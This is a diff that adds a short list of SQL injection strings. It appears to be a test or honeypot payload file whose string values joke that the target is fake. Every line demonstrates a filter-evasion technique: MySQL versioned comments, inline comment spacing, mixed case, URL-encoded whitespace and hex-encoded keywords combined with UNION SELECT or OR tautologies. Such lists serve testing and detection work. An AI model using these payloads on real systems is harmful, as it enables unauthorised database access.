@@ -1,0 +1,10 @@
+'/*!50000OR*/'still fake'='yep'--
+'/**/UNION/**/SELECT/**/'nope','not today'-- (comments cant hide the fakeness)
+' uNiOn SeLeCt 'cAsE dOeSnT mAtTeR iTs StIlL fAkE'--
+' UnIoN%0aSeLeCt%0a'newlines wont save you either'--
+' %55NION %53ELECT 'hex encoded union? still a fake door.'--
+'||'fake'='fake' (true! this IS fake!)
+' && 'working'='no'-- (accurate boolean logic at last)
+'%09OR%09'tab separated'='still fake'--
+'%0aOR%0a'newline separated'='also fake'--
+' /*!UNION*/ /*!SELECT*/ 'even','mysql','comments','cant','help'--
